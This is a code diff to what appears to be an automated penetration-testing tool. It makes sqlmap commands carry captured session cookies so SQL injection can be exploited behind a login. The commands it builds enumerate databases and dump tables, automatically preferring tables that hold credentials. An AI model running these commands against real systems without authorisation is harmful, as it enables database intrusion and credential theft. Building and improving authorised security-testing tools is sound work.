@@ -250,6 +250,19 @@ class ToolExecutor:
             flags += f" -H '{k}: {v}'"
         return flags
 
+    def _sqlmap_auth_flags(self) -> str:
+        """--cookie / -H flags carrying the captured session so sqlmap tests the AUTHENTICATED app.
+        DVWA (and most real targets) 302 to the login page without a session cookie, so sqlmap sees a
+        stable non-injectable redirect and reports 'not injectable' / dumps nothing — this is why the
+        SQLi the deterministic scanner CONFIRMED could not be dumped."""
+        flags = ""
+        if self._auth_cookies:
+            ck = "; ".join(f"{k}={v}" for k, v in self._auth_cookies.items())
+            flags += f" --cookie={self._sanitize_shell_arg(ck)}"
+        for k, v in (self._auth_headers or {}).items():
+            flags += f" -H {self._sanitize_shell_arg(f'{k}: {v}')}"
+        return flags
+
     _QP_TOOLS = {"sqlmap_url", "sqlmap_dump", "sqli_probe", "xss_test", "lfi_test", "ssti_test",
                  "open_redirect_test", "ssrf_test", "idor_test", "crlf_test", "commix_test",
                  "dalfox_xss", "xxe_test", "deserialization_test"}
@@ -1328,7 +1341,7 @@ class ToolExecutor:
         # injection confirmed early is no longer lost when sqlmap overruns on a WAF'd target.
         kali_to = max(60, eff_timeout - 15)
         out, err, code = self._ssh(
-            f"timeout {kali_to} sqlmap -u {self._sanitize_shell_arg(url)} --level={eff_level} --risk={eff_risk} "
+            f"timeout {kali_to} sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --level={eff_level} --risk={eff_risk} "
             f"{_conf_flags} --batch --random-agent --threads=5 --timeout=15 {tamper_flag} 2>/dev/null",
             timeout=eff_timeout)
         _cn = f"[fed web_audit-confirmed param '{_hint.get('param')}' -> {_conf_flags}] " if _hint else ""
@@ -1356,7 +1369,7 @@ class ToolExecutor:
         if not target:
             return False, "ERROR: Invalid target URL"
         out, err, code = self._ssh(
-            f"sqlmap -u {self._sanitize_shell_arg(target)} --forms --batch --crawl=3 --random-agent --threads=5 --timeout=15 2>/dev/null",
+            f"sqlmap -u {self._sanitize_shell_arg(target)}{self._sqlmap_auth_flags()} --forms --batch --crawl=3 --random-agent --threads=5 --timeout=15 2>/dev/null",
             timeout=300)
         return True, self._truncate(out or err)
 
@@ -1366,7 +1379,7 @@ class ToolExecutor:
             return False, "ERROR: Invalid URL"
         data = args.get("data", "")
         out, err, code = self._ssh(
-            f"sqlmap -u {self._sanitize_shell_arg(url)} --data={self._sanitize_shell_arg(data)} --batch --random-agent --level=3 --risk=2 --threads=5 --timeout=15 2>/dev/null",
+            f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --data={self._sanitize_shell_arg(data)} --batch --random-agent --level=3 --risk=2 --threads=5 --timeout=15 2>/dev/null",
             timeout=600)
         return True, self._truncate(out or err)
 
@@ -1386,16 +1399,17 @@ class ToolExecutor:
         _lvl = "--level=5 --risk=3 " if _hint else ""
         # Phase 1: List databases
         out_dbs, err_dbs, _ = self._ssh(
-            f"sqlmap -u {self._sanitize_shell_arg(url)} {_cf} {_lvl}--batch --random-agent --dbs --timeout=15 2>/dev/null", timeout=120)
+            f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} {_cf} {_lvl}--batch --random-agent --dbs --timeout=15 2>/dev/null",
+            timeout=int(os.getenv("SQLMAP_DBS_TIMEOUT_S", "240")))   # 120s wasn't enough to FIND the injection at level 5
         result = (out_dbs or err_dbs or "")
         # Phase 2: If table specified, dump it; otherwise try to find users/credentials
         if table and db:
             out_dump, err_dump, _ = self._ssh(
-                f"sqlmap -u {self._sanitize_shell_arg(url)} --batch --random-agent -D {self._sanitize_shell_arg(db)} -T {self._sanitize_shell_arg(table)} --dump --timeout=15 2>/dev/null", timeout=300)
+                f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --batch --random-agent -D {self._sanitize_shell_arg(db)} -T {self._sanitize_shell_arg(table)} --dump --timeout=15 2>/dev/null", timeout=300)
             result += "\n--- TABLE DUMP ---\n" + (out_dump or err_dump or "")
         elif db:
             out_tables, err_tables, _ = self._ssh(
-                f"sqlmap -u {self._sanitize_shell_arg(url)} --batch --random-agent -D {self._sanitize_shell_arg(db)} --tables --timeout=15 2>/dev/null", timeout=120)
+                f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --batch --random-agent -D {self._sanitize_shell_arg(db)} --tables --timeout=15 2>/dev/null", timeout=120)
             result += "\n--- TABLES ---\n" + (out_tables or err_tables or "")
         else:
             # #11: auto-discover using the REAL databases sqlmap just enumerated (not a
@@ -1413,12 +1427,12 @@ class ToolExecutor:
             if not dbs:
                 # No user DBs parsed — fall back to whatever the app is currently using.
                 out_cur, _e, _c = self._ssh(
-                    f"sqlmap -u {self._sanitize_shell_arg(url)} --batch --random-agent --current-db --timeout=15 2>/dev/null", timeout=90)
+                    f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --batch --random-agent --current-db --timeout=15 2>/dev/null", timeout=90)
                 result += "\n--- CURRENT DB ---\n" + (out_cur or "")
                 dbs = re.findall(r"current database:\s*'?([A-Za-z0-9_$]+)'?", out_cur or "", re.IGNORECASE)
             for cand in dbs[:3]:  # bound the work to the first few real databases
                 out_tables, err_tables, _ = self._ssh(
-                    f"sqlmap -u {self._sanitize_shell_arg(url)} --batch --random-agent -D {self._sanitize_shell_arg(cand)} --tables --timeout=15 2>/dev/null", timeout=120)
+                    f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --batch --random-agent -D {self._sanitize_shell_arg(cand)} --tables --timeout=15 2>/dev/null", timeout=120)
                 tables_result = out_tables or err_tables or ""
                 result += f"\n--- TABLES in {cand} ---\n" + tables_result
                 # Prefer a credentials-bearing table; else the first listed table (prove impact).
@@ -1430,7 +1444,7 @@ class ToolExecutor:
                     target_table = tnames[0] if tnames else None
                 if target_table:
                     out_creds, err_creds, _ = self._ssh(
-                        f"sqlmap -u {self._sanitize_shell_arg(url)} --batch --random-agent -D {self._sanitize_shell_arg(cand)} "
+                        f"sqlmap -u {self._sanitize_shell_arg(url)}{self._sqlmap_auth_flags()} --batch --random-agent -D {self._sanitize_shell_arg(cand)} "
                         f"-T {self._sanitize_shell_arg(target_table)} --dump --timeout=15 2>/dev/null", timeout=300)
                     result += f"\n--- DUMP {cand}.{target_table} ---\n" + (out_creds or err_creds or "")
                     break
